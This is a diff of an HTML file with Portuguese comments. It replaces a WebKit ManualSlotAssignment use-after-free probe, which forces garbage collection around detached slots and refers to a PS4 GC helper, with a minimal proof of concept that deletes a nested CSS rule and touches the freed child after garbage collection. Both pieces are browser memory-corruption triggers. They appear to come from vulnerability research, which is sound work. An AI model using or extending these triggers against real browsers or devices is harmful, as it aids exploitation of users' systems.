@@ -1,168 +1,62 @@
 <!DOCTYPE html>
 <html>
-<head>
-<meta charset="utf-8">
-<title>07 ManualSlotAssignment probe</title>
-</head>
 <body>
-<pre id="out" style="font:12px monospace; white-space:pre-wrap"></pre>
-<script>
-"use strict";
+  <h1>PoC Minima - Commit 34f6384</h1>
+  <div id="status">Executando...</div>
+  <pre id="log"></pre>
 
-const out = document.getElementById('out');
-const KEY = 'probe07';
-function log(s) { out.textContent += s + "\n"; }
-const tick = () => new Promise(r => setTimeout(r, 0));
-
-// Um crash reinicia a página. O progresso é salvo antes de cada caso.
-function saveState(state) {
-    try { localStorage.setItem(KEY, JSON.stringify(state)); } catch (e) {}
-}
-function loadState() {
-    try { return JSON.parse(localStorage.getItem(KEY)) || null; } catch (e) { return null; }
-}
-
-// --- GC ---------------------------------------------------------------
-// PLACEHOLDER: substituir pelo force-gc-ps4.js validado (forceGCSync).
-// Nos logs da rodada anterior, o canário falhou em grupos cujos ghosts
-// morreram normalmente. Por isso o canário é só informativo; a validade
-// do grupo é decidida pelos ghosts vivos.
-function pressure() {
-    const keep = [];
-    for (let i = 0; i < 32; i++)
-        keep.push(new Float64Array(131072)); // ~16 MiB
-    return keep.length;
-}
-
-// Retorna em quantas rodadas o canário foi coletado, ou -1 se não foi (informativo).
-async function forceGC(maxRounds = 20) {
-    let canary;
-    (() => { canary = new WeakRef({}); })();
-    await tick();
-    for (let round = 1; round <= maxRounds; round++) {
-        pressure();
-        await tick();
-        if (canary.deref() === undefined)
-            return round;
-    }
-    return -1;
-}
-
-function countAlive(cases) {
-    return cases.reduce((n, c) => n + c.ghostRefs.filter(r => r.deref() !== undefined).length, 0);
-}
-
-// --- Casos -------------------------------------------------------------
-function setup(ghosts, pumps) {
-    const host = document.body.appendChild(document.createElement('div'));
-    const shadowRoot = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
-
-    const targetSlot = shadowRoot.appendChild(document.createElement('slot'));
-    const otherSlot = shadowRoot.appendChild(document.createElement('slot'));
-    const childA = host.appendChild(document.createElement('span'));
-    const childB = host.appendChild(document.createElement('span'));
-    targetSlot.assign(childA);
-    otherSlot.assign(childB);
-
-    // Ghosts entram em m_slots via addSlotElementByName (verificado em SlotAssignment.cpp:460-472)
-    // e saem da árvore; a entrada só perde a chave quando o slot é coletado.
-    const ghostRefs = [];
-    for (let i = 0; i < ghosts; i++) {
-        const ghost = shadowRoot.appendChild(document.createElement('slot'));
-        ghost.remove();
-        ghostRefs.push(new WeakRef(ghost));
+  <script>
+    function gc() {
+      function gcRec(n) {
+        if (n < 1)
+          return {};
+        var temp = { i: "ab" + i + (i / 100000) };
+        temp += "foo";
+        gcRec(n - 1);
+      }
+      for (var i = 0; i < 10000; i++)
+        gcRec(10);
     }
 
-    // Oráculo fraco: o valor lido de effectiveCurrent após o rehash pode ser igual
-    // ao que o código esperaria, então "sem desvio" não refuta o UAF.
-    const counter = { slotchange: 0 };
-    const onSlotchange = () => { counter.slotchange++; };
-    targetSlot.addEventListener('slotchange', onSlotchange);
-    otherSlot.addEventListener('slotchange', onSlotchange);
+    (function () {
+      var logEl = document.getElementById("log");
+      var statusEl = document.getElementById("status");
+      var lines = [];
 
-    return { host, targetSlot, pumps, ghosts, ghostRefs, counter };
-}
+      function log(msg) {
+        lines.push(msg);
+        logEl.textContent = lines.join("\n");
+      }
 
-function trigger(c) {
-    saveState({ stage: 'running', ghosts: c.ghosts, pumps: c.pumps });
+      try {
+        var style = document.createElement("style");
+        document.head.appendChild(style);
+        var sheet = style.sheet;
 
-    // Cada assignedNodes() faz um m_slots.ensure e conta para o limiar de limpeza.
-    for (let i = 0; i < c.pumps; i++)
-        c.targetSlot.assignedNodes();
+        sheet.insertRule(".outer { color: red; & .nested { color: blue; } }", 0);
+        var nestedRules = sheet.cssRules[0].cssRules;
+        log("Regras aninhadas obtidas: " + nestedRules.length);
 
-    // Reatribuir dispara tearDownRenderersAfterSlotChange; o ComposedTreeIterator
-    // chega em otherSlot e chama assignedNodes(), que pode reidratar m_slots.
-    c.targetSlot.assign(c.host.appendChild(document.createElement('span')));
-    c.host.remove();
-}
+        sheet.deleteRule(0);
+        log("Regra pai removida via deleteRule(0).");
 
-// --- Execução ----------------------------------------------------------
-async function runGroup(ghosts) {
-    saveState({ stage: 'running', ghosts, pumps: -1 }); // pumps -1: fase de setup/GC
+        gc();
+        log("Primeira chamada a gc() concluida.");
 
-    // pumps = 0 é o controle; depois, a faixa completa 1..3g para cobrir o limiar.
-    const pumpValues = [0];
-    for (let p = 1; p <= ghosts * 3; p++)
-        pumpValues.push(p);
+        var nested = nestedRules[0];
+        nestedRules = null;
 
-    const cases = pumpValues.map(p => setup(ghosts, p));
-    await tick(); // flush dos slotchange de setup, antes de zerar os contadores
-    for (const c of cases)
-        c.counter.slotchange = 0;
+        gc();
+        log("Segunda chamada a gc() concluida.");
 
-    const total = ghosts * cases.length;
-    let alive = total;
-    let rounds = -1;
-    let attempts = 0;
-    for (attempts = 1; attempts <= 5; attempts++) {
-        rounds = await forceGC();
-        alive = countAlive(cases);
-        if (alive <= total * 0.05)
-            break;
-    }
-
-    const msg = `ghosts=${ghosts}: casos=${cases.length}, ghosts vivos=${alive}/${total}, ` +
-                `tentativas de GC=${attempts > 5 ? 5 : attempts}, canário=${rounds}`;
-    if (alive > total * 0.05) {
-        log(msg + '  [GC não coletou ghosts após 5 tentativas: grupo inválido, pulando]');
-        saveState({ stage: 'idle' });
-        return;
-    }
-    log(msg);
-
-    // Um layout dá renderer aos hosts; sem renderer, tearDownRenderersAfterSlotChange retorna cedo.
-    document.body.offsetHeight;
-
-    for (const c of cases)
-        trigger(c);
-
-    await tick();
-    await tick();
-
-    const base = cases[0].counter.slotchange;
-    const deviations = cases.slice(1)
-        .filter(c => c.counter.slotchange !== base)
-        .map(c => `p${c.pumps}=${c.counter.slotchange}`);
-    log(`  controle(p0)=${base}; casos executados=${cases.length}; desvios: ${deviations.length ? deviations.join(' ') : 'nenhum'}`);
-
-    saveState({ stage: 'idle' });
-}
-
-(async () => {
-    const prev = loadState();
-    let start = 20;
-    if (prev && prev.stage === 'running') {
-        const where = prev.pumps < 0 ? 'fase de setup/GC' : `pumps=${prev.pumps}`;
-        log(`Execução anterior interrompida (provável crash): ghosts=${prev.ghosts}, ${where}. Continuando no grupo seguinte.`);
-        start = prev.ghosts + 10;
-    }
-
-    for (let g = start; g <= 100; g += 10)
-        await runGroup(g);
-
-    saveState({ stage: 'finished' });
-    log('Fim da varredura. Sem desvios não significa ausência de UAF: o oráculo de slotchange é fraco.');
-})();
-</script>
+        var parentAfter = nested ? nested.parentRule : null;
+        log("nested.parentRule apos GC: " + parentAfter);
+        statusEl.textContent = "Concluido (verifique o log / comportamento de memoria).";
+      } catch (e) {
+        log("Excecao: " + (e && e.stack ? e.stack : e));
+        statusEl.textContent = "Erro durante execucao.";
+      }
+    })();
+  </script>
 </body>
 </html>
